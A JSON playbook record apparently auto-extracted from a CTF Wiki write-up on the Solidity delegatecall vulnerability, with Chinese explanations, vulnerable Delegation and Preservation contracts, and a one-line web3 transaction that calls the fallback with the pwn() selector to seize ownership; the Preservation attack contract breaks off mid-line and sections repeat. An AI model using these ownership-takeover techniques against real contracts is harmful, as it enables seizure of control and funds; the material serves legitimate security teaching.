@@ -1,0 +1,253 @@
+{
+  "id": "ctf-wiki-ctf-wiki-84970c6216fe",
+  "technique_id": "TECH-A037AE7609ECBCB1",
+  "name": "Delegatecall",
+  "category": "misc",
+  "schema_category": "misc",
+  "subcategory": "blockchain",
+  "platform": "CTF Wiki",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [],
+  "description": "在 Solidity 中，call 函数簇可以实现跨合约的函数调用功能，其中包括 call、delegatecall 和 callcode 三种方式。",
+  "concept": "在 Solidity 中，call 函数簇可以实现跨合约的函数调用功能，其中包括 call、delegatecall 和 callcode 三种方式。",
+  "objective": "Reproduce the documented solution for Delegatecall and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "调用模型",
+    "威胁分析",
+    "威胁分析 (command 2)",
+    "原因分析"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ctf-wiki/ctf-wiki",
+    "url": "https://github.com/ctf-wiki/ctf-wiki/blob/22795492eff4b7ffa633a041db5302b03a9120d3/docs/zh/docs/blockchain/ethereum/attacks/delegatecall.md",
+    "author": "ctf-wiki",
+    "license": "custom/see LICENSE",
+    "path": "docs/zh/docs/blockchain/ethereum/attacks/delegatecall.md",
+    "commit": "22795492eff4b7ffa633a041db5302b03a9120d3",
+    "retrieved_at": "2026-11-26T11:49:35.994444+00:00",
+    "content_sha256": "240200ba37fa64de7c46873c26b3b842590cd4baeccb16d874fc410ddbd7beb6",
+    "usage_note": "Derived methodology; source repository license: custom/see LICENSE.",
+    "playbook_sha256": "5ed0840f668862ad8051c31f42f0a883ef77a0df15fc96745da293aed4ecf2dc",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 0,
+      "passed": 0,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/ctf-wiki/ctf-wiki/blob/22795492eff4b7ffa633a041db5302b03a9120d3/docs/zh/docs/blockchain/ethereum/attacks/delegatecall.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ctf-wiki/ctf-wiki/blob/22795492eff4b7ffa633a041db5302b03a9120d3/docs/zh/docs/blockchain/ethereum/attacks/delegatecall.md"
+  ],
+  "source_repository": "ctf-wiki/ctf-wiki",
+  "author": "ctf-wiki",
+  "license": "custom/see LICENSE",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:49:35.994491+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Delegatecall",
+      "general",
+      "CTF Wiki"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "playbook",
+      "phase": "analysis",
+      "title": "调用模型",
+      "action": "这些函数提供了灵活的方式与合约进行交互，并且可以接受任何长度、任何类型的参数，其传入的参数会被填充至 32 字节最后拼接为一个字符串序列，由 EVM 解析执行。 在函数调用的过程中，Solidity 中的内置变量 msg 会随着调用的发起而改变，msg 保存了调用方的信息包括：调用发起的地址，交易金额，被调用函数字符序列等。\n\nDocumented artifact:\n.call(...) returns (bool)\n.callcode(...) returns (bool)\n.delegatecall(...) returns (bool)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "威胁分析",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "playbook-2",
+      "phase": "analysis",
+      "title": "威胁分析",
+      "action": "参考函数原型，我们知道，delegatecall 调用有 address 和 msg.data 两个参数 若 msg.data 可控，则可调用 address 处任意函数 对于这个例子，攻击者如何成为 owner 呢？ 其实我们只需调用 Delegation 的假 pwn() 即可，这样就会触发 Delegation 的 fallback，这样 pwn 的函数签名哈希就会放在 msg.data[0:4] 了，这样就会只需 delegate 的 pwn() 把 owner 变成自己，如下所示即可（这就是因为 msg.data 可控导致的） 若 msg.data 和 address 都可控，则可调用任意 address 处的任意函数 同理，只不过额外加了 address 是可控的这个条件，不再作分析\n\nDocumented artifact:\npragma solidity ^0.4.18;\n\ncontract Delegate {\n\n    address public owner;\n\n    function Delegate(address _owner) public {\n        owner = _owner;\n    }\n\n    function pwn() public {\n        owner = msg.sender;\n    }\n}\n\ncontract Delegation {\n\n    address public owner;\n    Delegate delegate;\n\n    function Delegation(address _delegateAddress) public {\n        delegate = Delegate(_delegateAddress);\n        owner = msg.sender;\n    }\n\n    function() public {\n        if(delegate.delegatecall(msg.data)) {\n            this;\n        }\n    }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "solidity",
+      "tool": "",
+      "expected": "",
+      "next_step": "原因分析",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "command-2",
+      "phase": "analysis",
+      "title": "威胁分析 (command 2)",
+      "action": "参考函数原型，我们知道，delegatecall 调用有 address 和 msg.data 两个参数 若 msg.data 可控，则可调用 address 处任意函数 对于这个例子，攻击者如何成为 owner 呢？ 其实我们只需调用 Delegation 的假 pwn() 即可，这样就会触发 Delegation 的 fallback，这样 pwn 的函数签名哈希就会放在 msg.data[0:4] 了，这样就会只需 delegate 的 pwn() 把 owner 变成自己，如下所示即可（这就是因为 msg.data 可控导致的） 若 msg.data 和 address 都可控，则可调用任意 address 处的任意函数 同理，只不过额外加了 address 是可控的这个条件，不再作分析\n\nDocumented artifact:\ncontract.sendTransaction({data: web3.sha3(\"pwn()\").slice(0,10)})",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "原因分析",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "playbook-3",
+      "phase": "analysis",
+      "title": "原因分析",
+      "action": "来看上面这个例子，假设合约 A 部署后地址为 address_a，合约 B 部署后地址为 address_b，使用 外部账户 C 调用 withdelegatecall(address_a)，address_a 和 address_b 中的 b、c 变量分别是多少？结果如下 address_a 合约中，c = 0，b = 0；address_b 合约中，b = 0，c = address_b 修改的不是 B 合约中的 b 变量，而是修改了 B 合约中的 c 变量 sstore 即访存指令，可以看到写入的是 1 号存储位，1号存储位 在 B 合约中即对应变量 c，在 A 合约中则对应变量 b，所以事实上调用 delegatecall 来使用 Storage 变量时依据并不是变量名，而是变量的存储位，这样的话我们就可以达到覆盖相关变量的目的。\n\nDocumented artifact:\npragma solidity ^0.4.23;\n\ncontract A {\n    address public c;\n    address public b;\n    \n    function test() public returns (address a) {\n        a = address(this);\n        b = a;\n    }\n}\n\ncontract B {\n    address public b;\n    address public c;\n    \n    function withdelegatecall(address testaddress) public {\n        testaddress.delegatecall(bytes4(keccak256(\"test()\")));\n    }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "solidity",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exp",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exp",
+      "phase": "analysis",
+      "title": "Exp",
+      "action": "先调用 attack1() ，再调用 attack2() 即可\n\nDocumented artifact:\npragma solidity ^0.4.23;\n\ncontract Preservation {\n\n  // public library contracts \n  address public timeZone1Library;\n  address public timeZone2Library;\n  address public owner; \n  uint storedTime;\n  // Sets the function signature for delegatecall\n  bytes4 constant setTimeSignature = bytes4(keccak256(\"setTime(uint256)\"));\n\n  constructor(address _timeZone1LibraryAddress, address _timeZone2LibraryAddress) public {\n    timeZone1Library = _timeZone1LibraryAddress; \n    timeZone2Library = _timeZone2LibraryAddress; \n    owner = msg.sender;\n  }\n \n  // set the time for timezone 1\n  function setFirstTime(uint _timeStamp) public {\n    timeZone1Library.delegatecall(setTimeSignature, _timeStamp);\n  }\n\n  // set the time for timezone 2\n  function setSecondTime(uint _timeStamp) public {\n    timeZone2Library.delegatecall(setTimeSignature, _timeStamp);\n  }\n}\n\n// Simple library contract to set the time\ncontract LibraryContract {\n\n  // stores a timestamp \n  uint storedTime;  \n\n  function setTime(uint _time) public {\n    storedTime = _time;\n  }\n}\n\ncontract attack {\n    address public timeZone1Library;\n    address public timeZone2Library;\n    address public owner;\n    \n    address instance_address = 0x7c",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "solidity",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "playbook",
+      "phase": "analysis",
+      "title": "调用模型",
+      "action": "这些函数提供了灵活的方式与合约进行交互，并且可以接受任何长度、任何类型的参数，其传入的参数会被填充至 32 字节最后拼接为一个字符串序列，由 EVM 解析执行。 在函数调用的过程中，Solidity 中的内置变量 msg 会随着调用的发起而改变，msg 保存了调用方的信息包括：调用发起的地址，交易金额，被调用函数字符序列等。\n\nDocumented artifact:\n.call(...) returns (bool)\n.callcode(...) returns (bool)\n.delegatecall(...) returns (bool)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "威胁分析",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "playbook-2",
+      "phase": "analysis",
+      "title": "威胁分析",
+      "action": "参考函数原型，我们知道，delegatecall 调用有 address 和 msg.data 两个参数 若 msg.data 可控，则可调用 address 处任意函数 对于这个例子，攻击者如何成为 owner 呢？ 其实我们只需调用 Delegation 的假 pwn() 即可，这样就会触发 Delegation 的 fallback，这样 pwn 的函数签名哈希就会放在 msg.data[0:4] 了，这样就会只需 delegate 的 pwn() 把 owner 变成自己，如下所示即可（这就是因为 msg.data 可控导致的） 若 msg.data 和 address 都可控，则可调用任意 address 处的任意函数 同理，只不过额外加了 address 是可控的这个条件，不再作分析\n\nDocumented artifact:\npragma solidity ^0.4.18;\n\ncontract Delegate {\n\n    address public owner;\n\n    function Delegate(address _owner) public {\n        owner = _owner;\n    }\n\n    function pwn() public {\n        owner = msg.sender;\n    }\n}\n\ncontract Delegation {\n\n    address public owner;\n    Delegate delegate;\n\n    function Delegation(address _delegateAddress) public {\n        delegate = Delegate(_delegateAddress);\n        owner = msg.sender;\n    }\n\n    function() public {\n        if(delegate.delegatecall(msg.data)) {\n            this;\n        }\n    }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "solidity",
+      "tool": "",
+      "expected": "",
+      "next_step": "原因分析",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "command-2",
+      "phase": "analysis",
+      "title": "威胁分析 (command 2)",
+      "action": "参考函数原型，我们知道，delegatecall 调用有 address 和 msg.data 两个参数 若 msg.data 可控，则可调用 address 处任意函数 对于这个例子，攻击者如何成为 owner 呢？ 其实我们只需调用 Delegation 的假 pwn() 即可，这样就会触发 Delegation 的 fallback，这样 pwn 的函数签名哈希就会放在 msg.data[0:4] 了，这样就会只需 delegate 的 pwn() 把 owner 变成自己，如下所示即可（这就是因为 msg.data 可控导致的） 若 msg.data 和 address 都可控，则可调用任意 address 处的任意函数 同理，只不过额外加了 address 是可控的这个条件，不再作分析\n\nDocumented artifact:\ncontract.sendTransaction({data: web3.sha3(\"pwn()\").slice(0,10)})",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "原因分析",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "playbook-3",
+      "phase": "analysis",
+      "title": "原因分析",
+      "action": "来看上面这个例子，假设合约 A 部署后地址为 address_a，合约 B 部署后地址为 address_b，使用 外部账户 C 调用 withdelegatecall(address_a)，address_a 和 address_b 中的 b、c 变量分别是多少？结果如下 address_a 合约中，c = 0，b = 0；address_b 合约中，b = 0，c = address_b 修改的不是 B 合约中的 b 变量，而是修改了 B 合约中的 c 变量 sstore 即访存指令，可以看到写入的是 1 号存储位，1号存储位 在 B 合约中即对应变量 c，在 A 合约中则对应变量 b，所以事实上调用 delegatecall 来使用 Storage 变量时依据并不是变量名，而是变量的存储位，这样的话我们就可以达到覆盖相关变量的目的。\n\nDocumented artifact:\npragma solidity ^0.4.23;\n\ncontract A {\n    address public c;\n    address public b;\n    \n    function test() public returns (address a) {\n        a = address(this);\n        b = a;\n    }\n}\n\ncontract B {\n    address public b;\n    address public c;\n    \n    function withdelegatecall(address testaddress) public {\n        testaddress.delegatecall(bytes4(keccak256(\"test()\")));\n    }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "solidity",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exp",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exp",
+      "phase": "analysis",
+      "title": "Exp",
+      "action": "先调用 attack1() ，再调用 attack2() 即可\n\nDocumented artifact:\npragma solidity ^0.4.23;\n\ncontract Preservation {\n\n  // public library contracts \n  address public timeZone1Library;\n  address public timeZone2Library;\n  address public owner; \n  uint storedTime;\n  // Sets the function signature for delegatecall\n  bytes4 constant setTimeSignature = bytes4(keccak256(\"setTime(uint256)\"));\n\n  constructor(address _timeZone1LibraryAddress, address _timeZone2LibraryAddress) public {\n    timeZone1Library = _timeZone1LibraryAddress; \n    timeZone2Library = _timeZone2LibraryAddress; \n    owner = msg.sender;\n  }\n \n  // set the time for timezone 1\n  function setFirstTime(uint _timeStamp) public {\n    timeZone1Library.delegatecall(setTimeSignature, _timeStamp);\n  }\n\n  // set the time for timezone 2\n  function setSecondTime(uint _timeStamp) public {\n    timeZone2Library.delegatecall(setTimeSignature, _timeStamp);\n  }\n}\n\n// Simple library contract to set the time\ncontract LibraryContract {\n\n  // stores a timestamp \n  uint storedTime;  \n\n  function setTime(uint _time) public {\n    storedTime = _time;\n  }\n}\n\ncontract attack {\n    address public timeZone1Library;\n    address public timeZone2Library;\n    address public owner;\n    \n    address instance_address = 0x7c",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "solidity",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:49:36.314393+00:00",
+  "updated_at": "2026-11-29T12:11:22+00:00"
+}
